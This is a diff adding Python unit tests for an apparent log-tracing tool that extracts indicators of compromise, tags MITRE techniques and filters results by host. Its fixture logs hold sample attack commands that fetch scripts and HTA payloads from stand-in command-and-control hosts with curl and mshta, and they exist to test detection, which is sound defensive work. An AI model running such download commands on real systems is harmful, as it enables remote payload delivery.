@@ -508,6 +508,151 @@ class TestTraceGraphDB(unittest.TestCase):
             self.assertEqual(resps[1]["result"]["total"], 1)
             self.assertEqual(resps[2]["result"]["total"], 1)
 
+    def test_db_and_rpc_selective_ioc_export(self) -> None:
+        with tempfile.TemporaryDirectory(prefix="mh_ioc_db_") as tmp:
+            db_p = os.path.join(tmp, "ioc.db")
+            log_p = os.path.join(tmp, "ioc.log")
+            with open(log_p, "w", encoding="utf-8") as fh:
+                fh.write("2026-12-11 10:00:00 curl -s https://dl.evil.invalid/p.sh -o /tmp/p.sh\n")
+                fh.write("2026-12-11 10:01:00 ssh admin@10.20.30.40\n")
+                fh.write("2026-12-11 10:02:00 curl -s https://dl.evil.invalid/p2.sh -o /tmp/p2.sh\n")
+
+            env = os.environ.copy()
+            env["PYTHONPATH"] = _SRC_DIR
+            db_csv = os.path.join(tmp, "db_iocs.csv")
+            p = subprocess.run(
+                [
+                    sys.executable, "-B", "-m", "motlhala", "trace",
+                    "--db", db_p, f"app01:sh={log_p}",
+                    "--extract", "fqdn,ip", "--extract-out", db_csv,
+                ],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p.returncode, 0, p.stderr)
+            with open(db_csv, encoding="utf-8", newline="") as fh:
+                rows = list(csv.DictReader(fh))
+            pairs = {(r["ioc_type"], r["ioc_value"].lower()) for r in rows}
+            self.assertIn(("fqdn", "dl.evil.invalid"), pairs)
+            self.assertIn(("ip", "10.20.30.40"), pairs)
+
+            # RPC export_iocs with mitre_filter=T1105 + unique=True
+            rpc_csv = os.path.join(tmp, "rpc_iocs.csv")
+            reqs = [
+                {
+                    "id": 1,
+                    "method": "export_iocs",
+                    "params": {
+                        "ioc_types": "fqdn,ip",
+                        "path": rpc_csv,
+                        "unique": True,
+                        "mitre_filter": "T1105",
+                    },
+                }
+            ]
+            p_rpc = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--_rpc"],
+                input="\n".join(json.dumps(r) for r in reqs) + "\n",
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_rpc.returncode, 0, p_rpc.stderr)
+            resp = json.loads(p_rpc.stdout.strip())
+            self.assertTrue(resp["ok"], resp)
+            self.assertEqual(resp["result"]["count"], 1)
+            with open(rpc_csv, encoding="utf-8", newline="") as fh:
+                rrows = list(csv.DictReader(fh))
+            self.assertEqual(len(rrows), 1)
+            self.assertEqual(rrows[0]["ioc_value"], "dl.evil.invalid")
+            self.assertEqual(rrows[0]["hit_count"], "2")
+            self.assertIn("T1105", rrows[0]["mitre_techniques"])
+
+    def test_multi_host_focus_queries_and_filtered_ioc_export(self) -> None:
+        with tempfile.TemporaryDirectory(prefix="mh_hosts_focus_") as tmp:
+            db_p = os.path.join(tmp, "hosts.db")
+            csv_p = os.path.join(tmp, "hosts.csv")
+            with open(csv_p, "w", encoding="utf-8", newline="") as fh:
+                w = csv.writer(fh)
+                w.writerow(["ts", "host", "text"])
+                w.writerow(["2026-12-12 09:00:00", "web01", "curl -s https://web-c2.invalid/p.sh -o /tmp/p.sh"])
+                w.writerow(["2026-12-12 09:01:00", "app02", "mshta.exe https://app-c2.invalid/x.hta"])
+                w.writerow(["2026-12-12 09:02:00", "db03", "ssh admin@10.30.30.30"])
+
+            env = os.environ.copy()
+            env["PYTHONPATH"] = _SRC_DIR
+            p_ing = subprocess.run(
+                [
+                    sys.executable, "-B", "-m", "motlhala", "trace",
+                    "--db", db_p, csv_p,
+                    "--ts-col", "ts", "--host-col", "host", "--event-col", "text",
+                ],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_ing.returncode, 0, p_ing.stderr)
+
+            with trace_db.TraceGraphDB(db_p) as db:
+                hs = db.list_hosts()
+                self.assertEqual({h["host"] for h in hs}, {"web01", "app02", "db03"})
+
+                s_one = db.get_graph_summary(hosts=["web01"])
+                self.assertEqual(s_one["events"], 1)
+                self.assertEqual(s_one["hosts_count"], 1)
+                self.assertEqual(s_one["total_hosts"], 3)
+
+                ev_two = db.list_events(hosts=["web01", "db03"])
+                self.assertEqual(ev_two["total"], 2)
+                self.assertEqual({e["host"] for e in ev_two["events"]}, {"web01", "db03"})
+
+                mb_web = db.get_mitre_breakdown(hosts=["web01"])
+                self.assertNotIn("T1218.005", {t["id"] for t in mb_web["techniques"]})
+
+                nodes_web = db.list_nodes(hosts=["web01"])
+                n_labels = {n["label"].lower() for n in nodes_web}
+                self.assertIn("web01", n_labels)
+                self.assertNotIn("app02", n_labels)
+
+                foc_csv = os.path.join(tmp, "web01_iocs.csv")
+                db.export_iocs_csv(["fqdn", "ip"], foc_csv, hosts=["web01"])
+                with open(foc_csv, encoding="utf-8", newline="") as fh:
+                    vals = {r["ioc_value"].lower() for r in csv.DictReader(fh)}
+                self.assertIn("web-c2.invalid", vals)
+                self.assertNotIn("app-c2.invalid", vals)
+                self.assertNotIn("10.30.30.30", vals)
+
+            # CLI --db --only-host --extract
+            cli_csv = os.path.join(tmp, "cli_focus.csv")
+            p_cli = subprocess.run(
+                [
+                    sys.executable, "-B", "-m", "motlhala", "trace",
+                    "--db", db_p, "--only-host", "web01,db03",
+                    "--extract", "fqdn,ip", "--extract-out", cli_csv,
+                ],
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_cli.returncode, 0, p_cli.stderr)
+            with open(cli_csv, encoding="utf-8", newline="") as fh:
+                cvals = {r["ioc_value"].lower() for r in csv.DictReader(fh)}
+            self.assertIn("web-c2.invalid", cvals)
+            self.assertIn("10.30.30.30", cvals)
+            self.assertNotIn("app-c2.invalid", cvals)
+
+            # RPC list_hosts + export_iocs with hosts filter
+            rpc_csv = os.path.join(tmp, "rpc_focus.csv")
+            reqs = [
+                {"id": 1, "method": "list_hosts"},
+                {"id": 2, "method": "export_iocs", "params": {"ioc_types": "fqdn,ip", "path": rpc_csv, "hosts": ["app02"]}},
+            ]
+            p_rpc = subprocess.run(
+                [sys.executable, "-B", "-m", "motlhala", "trace", "--db", db_p, "--_rpc"],
+                input="\n".join(json.dumps(r) for r in reqs) + "\n",
+                capture_output=True, text=True, env=env,
+            )
+            self.assertEqual(p_rpc.returncode, 0, p_rpc.stderr)
+            resps = [json.loads(ln) for ln in p_rpc.stdout.splitlines() if ln.strip()]
+            self.assertTrue(all(r["ok"] for r in resps), resps)
+            self.assertEqual(len(resps[0]["result"]), 3)
+            with open(rpc_csv, encoding="utf-8", newline="") as fh:
+                rvals = {r["ioc_value"].lower() for r in csv.DictReader(fh)}
+            self.assertEqual(rvals, {"app-c2.invalid"})
+
 
 if __name__ == "__main__":
     unittest.main()
